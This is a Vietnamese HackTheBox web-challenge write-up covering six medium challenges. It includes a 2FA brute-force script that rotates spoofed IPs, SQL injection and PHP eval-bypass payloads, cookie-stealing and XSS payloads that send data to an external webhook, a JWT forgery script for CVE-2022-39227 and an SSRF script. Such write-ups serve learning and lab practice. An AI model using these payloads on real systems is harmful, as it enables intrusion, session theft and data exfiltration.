@@ -1,0 +1,587 @@
+---
+title: "HTB Web Challenges — Medium"
+description: "Write-up chi tiết các thử thách Web hạng Medium trên HackTheBox — bao gồm HAProxy bypass, SQL Injection, 2FA brute-force, PHP eval bypass, Prototype Pollution, Stored XSS, CSP bypass, JWT forgery và SSRF."
+date: "2026-07-29"
+category: "writeup"
+tags: ["htb", "hackthebox", "web", "medium", "sqli", "xss", "ssrf", "prototype-pollution", "jwt", "haproxy", "csp-bypass"]
+thumbnail: ""
+external_link: ""
+---
+
+## No-Threshold
+
+Trang web là một shop bán đồ ma thuật, tuy nhiên ta không thể đăng nhập.
+
+![No-Threshold - Giao diện trang web](/images/writeups/htb-web-medium/image1.png)
+
+Kiểm tra source code, trong file cấu hình, hệ thống sử dụng HAProxy làm proxy ngược để chặn người dùng bên ngoài truy cập vào trang đăng nhập (`/auth/login`) bằng cấu hình sau:
+
+![No-Threshold - Cấu hình HAProxy](/images/writeups/htb-web-medium/image2.png)
+
+Tuy nhiên, cấu hình chỉ kiểm tra chuỗi text thô `auth/login`. Nó thiếu chỉ thị `url_dec`, nên ta có thể mã hoá URL để bypass bộ lọc này.
+
+![No-Threshold - Source code login.py](/images/writeups/htb-web-medium/image3.png)
+
+Ngoài ra, trong file `login.py` còn sử dụng cộng chuỗi SQL thay vì sử dụng thủ tục hoá. Đây là lỗ hổng SQL Injection.
+
+![No-Threshold - SQL Injection](/images/writeups/htb-web-medium/image4.png)
+
+Ta có thể bypass dễ dàng với username: `admin' --`
+
+![No-Threshold - Đăng nhập thành công](/images/writeups/htb-web-medium/image5.png)
+
+Thành công! Tuy nhiên, trang web còn có cơ chế 2FA.
+
+![No-Threshold - Trang 2FA](/images/writeups/htb-web-medium/image6.png)
+
+Ở đây, trang web có cơ chế rate-limit, chỉ cho phép một địa chỉ IP nhập mã 2FA tối đa 20 lần, quá 20 lần là bị block với status code 429.
+
+![No-Threshold - Rate limit](/images/writeups/htb-web-medium/image7.png)
+
+Tuy nhiên HAProxy chỉ kiểm tra trường `X-Forwarded-For`, ta hoàn toàn có thể brute-force bằng cách thay địa chỉ IP trong mỗi request.
+
+Script khai thác:
+
+```python
+import asyncio
+import httpx
+import sys
+
+# CẤU HÌNH THÔNG TIN MỤC TIÊU
+TARGET_URL = "http://154.57.164.75:30861"
+# URL đã bypass HAProxy (mã hoá URL)
+LOGIN_URL = f"{TARGET_URL}/auth%2Flogin"
+VERIFY_URL = f"{TARGET_URL}/auth/verify-2fa"
+
+# Cấu hình luồng
+CONCURRENCY_LIMIT = 50  # Số lượng request gửi đồng thời
+
+async def brute_force_pin(client, pin, ip_address):
+    pin_str = f"{pin:04d}"
+    headers = {"X-Forwarded-For": ip_address}
+    data = {"2fa-code": pin_str}
+
+    try:
+        # Gửi request bất đồng bộ
+        res = await client.post(VERIFY_URL, data=data, headers=headers, timeout=10.0)
+
+        # Nếu mã trạng thái khác 400 (có thể là 302 chuyển hướng thành công hoặc 200)
+        if res.status_code != 400 and "Invalid 2FA Code!" not in res.text:
+            print(f"\n[+] TÌM THẤY MÃ 2FA CHÍNH XÁC: {pin_str}")
+            print(f"[+] Cookie hiện tại: {client.cookies}")
+
+            # Nếu Server chuyển hướng (302) tới trang Dashboard hoặc trang Admin
+            if res.status_code == 302 and "Location" in res.headers:
+                next_url = res.headers["Location"]
+                if next_url.startswith("/"):
+                    next_url = f"{TARGET_URL}{next_url}"
+                print(f"[*] Đang tự động truy cập trang tiếp theo: {next_url}")
+
+                # Gửi request có kèm sẵn session/cookie để lấy Flag
+                final_res = await client.get(next_url)
+                print(f"[+] Nội dung trang chứa Flag:\n{final_res.text}")
+            else:
+                print(f"[+] Phản hồi trực tiếp từ Server:\n{res.text}")
+
+            sys.exit(0)
+
+    except Exception as e:
+        pass
+
+async def main():
+    # Sử dụng httpx.AsyncClient để giữ nguyên Session và Cookie sau khi login thành công
+    async with httpx.AsyncClient(follow_redirects=False) as client:
+
+        # --- BƯỚC 1 & 2: SQL Injection để tạo Session ---
+        payload = {
+            "username": "admin' --",
+            "password": "any_password"
+        }
+        print("[*] Đang đăng nhập bằng SQL Injection...")
+        login_res = await client.post(LOGIN_URL, data=payload)
+
+        if login_res.status_code in [403, 400]:
+            print(f"[-] Đăng nhập thất bại. Mã trạng thái: {login_res.status_code}")
+            return
+
+        print("[+] Đăng nhập thành công. Đang tăng tốc vét cạn 2FA...")
+
+        # --- BƯỚC 3: Tạo danh sách tác vụ bất đồng bộ với IP xoay vòng ---
+        tasks = []
+        semaphore = asyncio.Semaphore(CONCURRENCY_LIMIT)
+
+        ip_base = "10.10."
+
+        # Hàm wrapper để giới hạn số lượng request chạy đồng thời
+        async def worker(pin, ip):
+            async with semaphore:
+                await brute_force_pin(client, pin, ip)
+
+        # Tạo sẵn danh sách 10,000 mã PIN và tính toán IP phù hợp (20 requests đổi IP một lần)
+        for pin in range(10000):
+            ip_group = pin // 20
+            octet3 = (ip_group // 250) + 1
+            octet4 = (ip_group % 250) + 1
+            current_ip = f"{ip_base}{octet3}.{octet4}"
+
+            tasks.append(worker(pin, current_ip))
+
+        # Kích hoạt chạy song song toàn bộ các tác vụ
+        print(f"[*] Đang quét song song với giới hạn {CONCURRENCY_LIMIT} luồng...")
+        await asyncio.gather(*tasks)
+
+        print("\n[-] Đã thử hết 10,000 mã nhưng không thành công.")
+
+if __name__ == "__main__":
+    asyncio.run(main())
+```
+
+---
+
+## pcalc
+
+Trang web cho ta một chiếc máy tính.
+
+![pcalc - Giao diện máy tính](/images/writeups/htb-web-medium/image8.png)
+
+Tuy nhiên, hệ thống không cho phép ta nhập chữ hay ký tự, từ đó không thể test được các lệnh OS CMD.
+
+![pcalc - Bộ lọc input](/images/writeups/htb-web-medium/image9.png)
+
+Kiểm tra mã nguồn, xuất hiện hàm `eval()` để chạy các phép tính nhập vào, lệnh này giúp thực thi PHP gây ra RCE, tuy nhiên, một bộ lọc cứng đã ngăn chặn điều đó (chặn ký tự và chữ cái, chỉ cho nhập số).
+
+![pcalc - Source code eval()](/images/writeups/htb-web-medium/image10.png)
+
+Điều kiện lọc:
+- **Điều kiện 1**: Không cho nhập quá 100 ký tự.
+- **Điều kiện 2**: Không chứa chữ cái, không chứa nháy đơn, nháy kép.
+
+![pcalc - Điều kiện lọc](/images/writeups/htb-web-medium/image11.png)
+
+Tuy nhiên, trong PHP ta có các cú pháp thay thế để bypass được bộ lọc trên:
+- Sử dụng **Backticks** `` ` `` thay cho nháy đơn.
+- Sử dụng **mã hoá Octal** (cơ số 8): Khi ta gõ `\143`, hệ thống sẽ đọc thành chữ `c`, v.v…
+
+Vậy ta hoàn toàn bypass được bằng payload: `` `\143\141\164\40\57\146\52` `` (tương đương `` `cat /f*` ``)
+
+![pcalc - Khai thác thành công](/images/writeups/htb-web-medium/image12.png)
+
+---
+
+## Sattrack
+
+Trang web là một trang kiểm soát vệ tinh, khá ngầu!
+
+![Sattrack - Giao diện trang web](/images/writeups/htb-web-medium/image13.png)
+
+Sau khi đăng nhập, ta thấy có tham số `message` nhưng không hiện gì, điều này gợi ý có một lớp validate phía sau.
+
+![Sattrack - Source code mergeObjects](/images/writeups/htb-web-medium/image14.png)
+
+Đọc source code của `/login`, ta nhận thấy hàm `mergeObjects` không có cơ chế lọc các cụm nguy hiểm như `__proto__`, `prototype`, … Đây là lỗ hổng **Prototype Pollution**.
+
+![Sattrack - Hàm loadScript](/images/writeups/htb-web-medium/image15.png)
+
+Hàm `loadScript` cấu hình sai: Nếu `window.settings.JS_FILES` đã tồn tại thì dùng luôn, không cần fetch config thật từ server. Vậy ta chỉ cần inject file JS vào prototype là có thể làm nhiễm độc cả hệ thống (RCE).
+
+Tuy nhiên, trang web còn có **CSP** (Content Security Policy) bảo vệ:
+
+![Sattrack - CSP policy](/images/writeups/htb-web-medium/image16.png)
+
+Phân tích CSP:
+- `script-src 'self' 'unsafe-inline'`: `'self'` cho phép load và thực thi JS miễn là URL cùng Origin (tức là endpoint nội bộ), domain lạ sẽ bị chặn. `'unsafe-inline'` cho phép chạy bất kỳ script inline nào.
+- `connect-src *`: Cho phép `fetch()` bất kỳ domain nào trên internet (áp dụng để lấy cookie nạn nhân, bắn ra webhook).
+
+Vậy ta cần tìm một endpoint nội bộ của chính site này mà attacker có thể khiến nó trả về nội dung do mình kiểm soát, rồi dùng chính URL đó làm `JS_FILES`.
+
+Endpoint đó nằm ở chức năng **share data**:
+
+```
+http://154.57.164.74:31578/partner/share?type=dashboard&data={...}
+```
+
+![Sattrack - Endpoint share](/images/writeups/htb-web-medium/image17.png)
+
+Đây là cấu trúc `{"<type>": "<data>"}`, trả về text. Tuy nhiên, ta có thể chèn JS vào bằng cách đóng chuỗi.
+
+![Sattrack - Chèn JS vào share endpoint](/images/writeups/htb-web-medium/image18.png)
+
+Từ đây, endpoint `/share` trở thành nơi thực thi JS tuỳ ý.
+
+Kết hợp các điều trên, ta được payload:
+
+```
+http://127.0.0.1/login?message={"text": "Invalid email or password", "__proto__": {"JS_FILES": ["http://127.0.0.1/partner/share?type=\"} alert(1337) //", "/static/js/login.js"]}}
+```
+
+Luồng chạy:
+1. Prototype Pollution ghi đè `JS_FILES`
+2. `loadScript` load file JS từ `/partner/share` chứa mã độc
+3. Mã JS được thực thi trên trình duyệt
+
+![Sattrack - Payload prototype pollution](/images/writeups/htb-web-medium/image19.png)
+
+![Sattrack - Alert thành công](/images/writeups/htb-web-medium/image20.png)
+
+Tuy nhiên, JS chỉ được thực thi trên máy của admin (khi bot của admin truy cập), nên ta sẽ đánh cắp cookie admin và gửi ra webhook:
+
+```
+http://127.0.0.1/login?message={"text": "Invalid email or password", "__proto__": {"JS_FILES": ["http://127.0.0.1/partner/share?type=\"} fetch(`http://app.hooklistener.com/w/my-first-endpoint-tfam/?cookie=${document.cookie}`) //", "/static/js/login.js"]}}
+```
+
+![Sattrack - Cookie trên webhook](/images/writeups/htb-web-medium/image21.png)
+
+Lấy được cookie JWT trong query string. Giải mã ra được:
+
+```json
+{
+  "user_id": 1,
+  "email": "admin@sattrack.htb",
+  "role": "admin",
+  "exp": 1785253417,
+  "iat": 1785167017
+}
+```
+
+Thay cookie vào và F5 trang web, sau đó truy cập `/admin`. Ta nhận được cờ.
+
+![Sattrack - Flag](/images/writeups/htb-web-medium/image22.png)
+
+---
+
+## The Galactic Times
+
+Trang web là một trang báo mạng, có chức năng feedback và xem feedback list (chỉ cho người dùng nội bộ xem).
+
+![The Galactic Times - Giao diện trang web](/images/writeups/htb-web-medium/image23.png)
+
+![The Galactic Times - Chức năng feedback](/images/writeups/htb-web-medium/image24.png)
+
+![The Galactic Times - Chuỗi hex](/images/writeups/htb-web-medium/image25.png)
+
+Xuất hiện cụm hex trên trang, tôi convert sang strings thì ăn cú lừa!
+
+![The Galactic Times - Hex decode troll](/images/writeups/htb-web-medium/image26.png)
+
+Phân tích source code, ta thấy cờ được giấu trong `/alien`, tuy nhiên endpoint này chỉ cho phép **localhost** truy cập. Ta không thể truy cập từ ngoài, cần có bot đọc hộ.
+
+![The Galactic Times - Endpoint /alien](/images/writeups/htb-web-medium/image27.png)
+
+![The Galactic Times - Localhost check](/images/writeups/htb-web-medium/image28.png)
+
+Tuy nhiên, trang web dính lỗi **Stored XSS** do dùng `!{}` (cho phép render Feedback của người dùng trực tiếp thành HTML) thay vì `#{}` an toàn.
+
+![The Galactic Times - Lỗi Stored XSS](/images/writeups/htb-web-medium/image29.png)
+
+![The Galactic Times - Template render](/images/writeups/htb-web-medium/image30.png)
+
+BOT được gọi mỗi khi có Feedback.
+
+![The Galactic Times - BOT tự động](/images/writeups/htb-web-medium/image31.png)
+
+BOT sẽ tự động vào `/list` sau mỗi Feedback. Từ đây, luồng tấn công của ta là:
+1. Attacker gửi feedback chứa mã XSS
+2. Feedback được lưu vào SQLite
+3. Bot tự động mở Chrome, truy cập `http://127.0.0.1:1337/list`
+4. Trang `/list` render feedback → XSS trigger!
+5. Bot chạy từ localhost → có quyền truy cập `/alien`
+
+Tuy nhiên, trang web có bộ luật **CSP** (Content Security Policy):
+
+![The Galactic Times - CSP policy](/images/writeups/htb-web-medium/image32.png)
+
+Điểm yếu trong CSP này:
+- `'unsafe-eval'` → cho phép `eval()`, `new Function()`, v.v.
+- `https://cdnjs.cloudflare.com/` → cho phép load bất kỳ thư viện JS nào từ cdnjs
+- Không có `navigate-to` → `document.location` redirect không bị chặn!
+
+Vậy ta đã đủ điều kiện khai thác, tiến hành tạo payload.
+
+**File `payload_test.json`:**
+
+```json
+{
+  "feedback": "<script src='https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.8.2/angular.min.js'></script><div ng-app>{{constructor.constructor('document.location=\"https://app.hooklistener.com/w/my-first-endpoint-tfam/?test=xss_works\"')()}}</div>"
+}
+```
+
+Gửi bằng PowerShell:
+
+```powershell
+$body = Get-Content -Raw "payload_test.json"
+Invoke-RestMethod -Uri "http://154.57.164.76:31298/api/submit" `
+  -Method POST -ContentType "application/json" -Body $body
+```
+
+![The Galactic Times - Test XSS thành công](/images/writeups/htb-web-medium/image33.png)
+
+![The Galactic Times - Webhook nhận request](/images/writeups/htb-web-medium/image34.png)
+
+Thành công! Từ đây ta tạo payload lấy cờ.
+
+**File `payloads.json`:**
+
+```json
+{
+  "feedback": "<script src='https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.8.2/angular.min.js'></script><div ng-app>{{constructor.constructor('var x=new XMLHttpRequest();x.open(\"GET\",\"/alien\",false);x.send();document.location=\"https://app.hooklistener.com/w/my-first-endpoint-tfam/?flag=\"+encodeURIComponent(x.responseText.substring(500,1200))')()}}</div>"
+}
+```
+
+Giải thích payload:
+
+```html
+<!-- 1. Load AngularJS từ cdnjs (CSP cho phép) -->
+<script src='https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.8.2/angular.min.js'>
+</script>
+
+<!-- 2. Angular tự bootstrap trên div có ng-app -->
+<div ng-app>
+
+  <!-- 3. Angular expression - thực thi code JavaScript -->
+  {{constructor.constructor(
+    'var x = new XMLHttpRequest();      // Tạo XHR request
+     x.open("GET", "/alien", false);     // Mở request ĐỒNG BỘ đến /alien
+     x.send();                           // Gửi request (bot từ localhost → OK)
+     document.location =                 // Redirect browser (bypass CSP)
+       "https://WEBHOOK/?flag=" +
+       encodeURIComponent(               // Encode Unicode-safe
+         x.responseText.substring(500,1200)  // Lấy phần chứa flag
+       )'
+  )()}}
+
+</div>
+```
+
+Gửi bằng PowerShell:
+
+```powershell
+$body = Get-Content -Raw "payloads.json"
+Invoke-RestMethod -Uri "http://154.57.164.76:31298/api/submit" `
+  -Method POST -ContentType "application/json" -Body $body
+```
+
+![The Galactic Times - Flag trên webhook](/images/writeups/htb-web-medium/image35.png)
+
+Thành công nhận được mã nguồn của `/alien` trong URL. Tiến hành URL decode.
+
+![The Galactic Times - Flag decoded](/images/writeups/htb-web-medium/image36.png)
+
+---
+
+## LockTalk
+
+Thử thách này yêu cầu người chơi khai thác 2 CVE:
+- Lỗ hổng cấu hình của HAProxy (**CVE-2023-45539**) để vượt tường lửa.
+- Lỗ hổng giả mạo chữ ký của thư viện python\_jwt (**CVE-2022-39227**) để chiếm admin, lấy cờ.
+
+![LockTalk - Giao diện](/images/writeups/htb-web-medium/image37.png)
+
+Cấu hình của HAProxy sẽ chặn tất cả các request `/api/v1/get_ticket`.
+
+![LockTalk - Cấu hình HAProxy](/images/writeups/htb-web-medium/image38.png)
+
+Tuy nhiên nó chỉ kiểm tra chuỗi trực tiếp.
+
+![LockTalk - HAProxy chỉ kiểm tra text thô](/images/writeups/htb-web-medium/image39.png)
+
+![LockTalk - Source code chi tiết](/images/writeups/htb-web-medium/image40.png)
+
+Ở đây ta chèn thêm **Fragment** vào URL path → `/api/v1/get_ticket#`, vì HAProxy chỉ kiểm tra chuỗi thô, nó thấy khác `/api/v1/get_ticket` nên cho qua. Tuy nhiên back-end lại cắt bỏ phần `#` (do Fragment và phần đằng sau nó không bao giờ được gửi đến máy chủ), khi đó path sẽ thành `/api/v1/get_ticket`, bypass thành công Proxy và nhận được JWT Token. Đây là **CVE-2023-45539**.
+
+![LockTalk - Bypass HAProxy bằng fragment](/images/writeups/htb-web-medium/image41.png)
+
+Ta đã nhận được token của user thường.
+
+![LockTalk - JWT Token nhận được](/images/writeups/htb-web-medium/image42.png)
+
+Ở đây ta sẽ tận dụng lỗi của thư viện `python_jwt` (phiên bản ≤3.3.3). Thông thường, một JWT Token gồm 3 phần: `Header.Payload.Signature`. Thư viện `python_jwt` ngoài việc đọc chuỗi 3 phần này thì còn hỗ trợ đọc Token dạng một đối tượng JSON (gọi là **JSON Serialization**).
+
+Để tận dụng dạng đọc này, ta sẽ sử dụng đối tượng JSON sau:
+
+```json
+{
+  " [Header gốc].[Payload giả mạo]. ": "",
+  "protected": "[Header gốc]",
+  "payload": "[Payload gốc]",
+  "signature": "[Signature gốc]"
+}
+```
+
+Thư viện `python_jwt` sẽ kiểm tra 3 trường `protected`, `payload` và `signature` để verify người dùng guest (hợp lệ), tuy nhiên sau khi xác thực thành công, thư viện lại dùng một hàm tách strings theo dấu chấm (`.`), khi này nó sẽ nhận Header gốc và payload giả mạo (admin) để trả quyền cho ta, từ đó ta leo lên được admin. Đây là **CVE-2022-39227**.
+
+![LockTalk - JWT verification flow](/images/writeups/htb-web-medium/image43.png)
+
+Script khai thác:
+
+```python
+import base64
+from json import dumps, loads
+
+# Hàm phụ trợ mã hóa/giải mã Base64 URL
+def base64url_decode(payload):
+    rem = len(payload) % 4
+    if rem > 0:
+        payload += "=" * (4 - rem)
+    return base64.urlsafe_b64decode(payload).decode("utf-8")
+
+def base64url_encode(data):
+    return (
+        base64.urlsafe_b64encode(data.encode("utf-8"))
+        .decode("utf-8")
+        .replace("=", "")
+    )
+
+# 1. Gán chuỗi Token thật của bạn vào biến token
+token = "eyJhbGciOiJQUzI1NiIsInR5cCI6IkpXVCJ9.eyJleHAiOj..."
+
+# 2. Tách chuỗi JWT thành 3 phần dựa vào dấu chấm
+[header, payload, signature] = token.split(".")
+
+# 3. Giải mã phần Payload gốc từ chuỗi Base64 sang JSON (Dictionary)
+parsed_payload = loads(base64url_decode(payload))
+
+# 4. Thay đổi giá trị quyền hạn từ "guest" thành "administrator"
+parsed_payload["role"] = "administrator"
+
+# 5. Mã hóa lại Payload đã sửa thành chuỗi Base64 URL
+fake_payload = base64url_encode(dumps(parsed_payload, separators=(",", ":")))
+
+# 6. Lắp ghép thành cấu trúc Token giả mạo hoàn chỉnh (Exploit Payload)
+forged_token = (
+    '{" '
+    + header
+    + "."
+    + fake_payload
+    + '.":"","protected":"'
+    + header
+    + '", "payload":"'
+    + payload
+    + '","signature":"'
+    + signature
+    + '"}'
+)
+
+print(forged_token)
+```
+
+Đã tạo được JWT giả mạo, tiến hành gửi request.
+
+![LockTalk - JWT giả mạo thành công](/images/writeups/htb-web-medium/image44.png)
+
+![LockTalk - Flag](/images/writeups/htb-web-medium/image45.png)
+
+---
+
+## Dusty Alleys
+
+Trang web là một trình giả lập hành vi của một robot, khá ngầu!
+
+![Dusty Alleys - Giao diện](/images/writeups/htb-web-medium/image46.png)
+
+Ứng dụng được triển khai trong môi trường Docker chạy **Nginx** đóng vai trò reverse proxy và một ứng dụng **Node.js** chạy ở cổng nội bộ 1337.
+
+Nginx được cấu hình chia làm 2 server block riêng biệt:
+
+**Server 1 (Default Server):**
+- Cấu hình: `listen 80 default_server; server_name alley.$SECRET_ALLEY;`
+- Nhiệm vụ: Lắng nghe mặc định ở cổng 80. Proxy toàn bộ request gửi tới `/alley` và `/think` vào ứng dụng Node.js tại `http://localhost:1337`.
+- Chú ý: Khi chuyển tiếp, Nginx gán header: `proxy_set_header Host $host;`
+
+**Server 2 (Protected Server):**
+- Cấu hình: `listen 80; server_name guardian.$SECRET_ALLEY;`
+- Nhiệm vụ: Chỉ xử lý các request có header `Host` khớp chính xác với `guardian.$SECRET_ALLEY` và điều hướng tới endpoint `/guardian`. Nó không phải là `default_server`.
+
+![Dusty Alleys - Cấu hình Nginx](/images/writeups/htb-web-medium/image47.png)
+
+Ứng dụng Node.js cung cấp 2 endpoint quan trọng:
+
+- `/think`: trả về toàn bộ HTTP Headers nhận được dưới dạng JSON.
+- `/guardian`: Nhận tham số `quote` từ người dùng, kiểm tra xem tên miền của `quote` có phải là `localhost` hay không thông qua lớp `new URL(quote)`. Nếu hợp lệ, ứng dụng sẽ dùng `node_fetch` gửi request đến URL đó và đính kèm FLAG trong header `Key: process.env.FLAG`.
+
+![Dusty Alleys - Source code endpoints](/images/writeups/htb-web-medium/image48.png)
+
+Để lấy được cờ, ta cần:
+1. Tìm được chuỗi `$SECRET_ALLEY` để truy cập được vào `/guardian`.
+2. Bypass bộ lọc `hostname=localhost` để khiến ứng dụng gửi cờ về server của ta.
+
+Thông thường với HTTP/1.1 hoặc HTTP/2, trình duyệt bắt buộc gửi kèm `Host` Header, nếu không Nginx sẽ từ chối. Nhưng với **HTTP/1.0** thì không bắt phải có `Host` header.
+
+Ta sẽ cố tình gửi request không có Host tới `/think`.
+
+![Dusty Alleys - HTTP/1.0 request](/images/writeups/htb-web-medium/image49.png)
+
+Từ đây, ta xác định được tên miền của vhost bảo mật là: `guardian.firstalleyontheleft.com`.
+
+![Dusty Alleys - Secret alley revealed](/images/writeups/htb-web-medium/image50.png)
+
+Khi đã vào được `/guardian`, ta gặp đoạn mã chống SSRF.
+
+![Dusty Alleys - Anti-SSRF code](/images/writeups/htb-web-medium/image51.png)
+
+Tuy nhiên, hàm `.endsWith("localhost")` để xác thực tên miền có thể bypass dễ dàng bằng sự bất đồng bộ của `new URL()` và `node_fetch`.
+
+Khi ta gửi payload `https://<server_kẻ_tấn_công>!localhost`, `new URL()` coi toàn bộ `attacker.com!localhost` là một hostname hợp lệ, hàm `.endsWith("localhost")` xác thực là hợp lệ và cho qua. Nhưng `node_fetch` lại cắt bỏ phần `!localhost` và chỉ gửi request tới tên miền của ta.
+
+![Dusty Alleys - Hostname bypass](/images/writeups/htb-web-medium/image52.png)
+
+![Dusty Alleys - SSRF thành công](/images/writeups/htb-web-medium/image53.png)
+
+Script khai thác đầy đủ:
+
+```python
+import socket
+import json
+import re
+import requests
+
+TARGET_HOST = "154.57.164.77"
+TARGET_PORT = 31034
+
+# --- Bước 1: Gửi HTTP/1.0 request thuần KHÔNG CÓ header Host qua Socket ---
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((TARGET_HOST, TARGET_PORT))
+
+# Gửi HTTP request thuần không chứa Host header
+raw_request = b"GET /think HTTP/1.0\r\n\r\n"
+s.sendall(raw_request)
+
+# Nhận response từ server
+response = b""
+while True:
+    chunk = s.recv(4096)
+    if not chunk:
+        break
+    response += chunk
+s.close()
+
+# Tách phần body JSON từ HTTP Response
+resp_text = response.decode("utf-8", errors="ignore")
+json_body = resp_text.split("\r\n\r\n", 1)[1]
+data = json.loads(json_body)
+
+host_header = data.get("host", "")
+print(f"[+] Header Host nhận được từ Nginx: {host_header}")
+
+# Tách lấy giá trị thực sự của SECRET_ALLEY
+secret_alley = host_header.replace("alley.", "")
+print(f"[+] Secret Alley thực sự: {secret_alley}")
+
+# --- Bước 2 & 3: Thực hiện SSRF qua /guardian với Host header đúng ---
+guardian_host = f"guardian.{secret_alley}"
+payload_url = f"http://{TARGET_HOST}:{TARGET_PORT}/guardian?quote=http://localhost:1337/think"
+
+resp2 = requests.get(payload_url, headers={"Host": guardian_host})
+
+print("\n[+] Kết quả Flag thu được:")
+print(resp2.text)
+```
+
+![Dusty Alleys - Flag](/images/writeups/htb-web-medium/image54.png)
+
+---
+
+## Tham khảo
+
+- [HackTheBox — Web Challenges](https://app.hackthebox.com/challenges)
+- [CVE-2023-45539 — HAProxy URI Fragment Bypass](https://nvd.nist.gov/vuln/detail/CVE-2023-45539)
+- [CVE-2022-39227 — python-jwt Signature Forgery](https://nvd.nist.gov/vuln/detail/CVE-2022-39227)
